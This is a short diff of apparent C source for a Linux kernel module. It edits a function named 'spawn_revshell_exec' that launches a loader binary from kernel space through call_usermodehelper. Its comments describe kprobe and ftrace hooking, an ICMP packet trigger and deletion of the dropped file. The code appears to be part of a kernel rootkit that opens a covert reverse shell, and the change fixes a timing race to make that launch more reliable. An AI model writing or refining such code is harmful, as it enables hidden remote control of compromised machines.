@@ -222,14 +222,12 @@ notrace static void spawn_revshell_exec(void)
                                         GFP_KERNEL, NULL, NULL, NULL);
     if (sub_info) {
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-        /* kprobe backend: static binary exec is fast (~20s under TCG).
-         * UMH_NO_WAIT: non-blocking, loader exec queued on system_wq.
-         * msleep(60s): trigger_inflight=1 for 60s prevents ICMP packets
-         * 2+3 from restarting spawn_revshell_exec (which would O_TRUNC
-         * the file before the loader binary is fully mapped). 60s >>
-         * static exec time (~20s), so the binary is safe. */
-        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
-        msleep(60 * 1000);
+        /* kprobe backend: static binary (single ELF, no dynamic linker)
+         * makes do_execve complete in ~5-10s under TCG vs >1500s dynamic.
+         * UMH_WAIT_EXEC guarantees exec starts before returning, then
+         * loader's main() runs immediately. Exec takes ~10s (static),
+         * trigger_inflight=1 during that — no O_TRUNC retrigger window. */
+        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
         /* >=4.17 ftrace (KVM/fast): UMH_NO_WAIT is fine. */
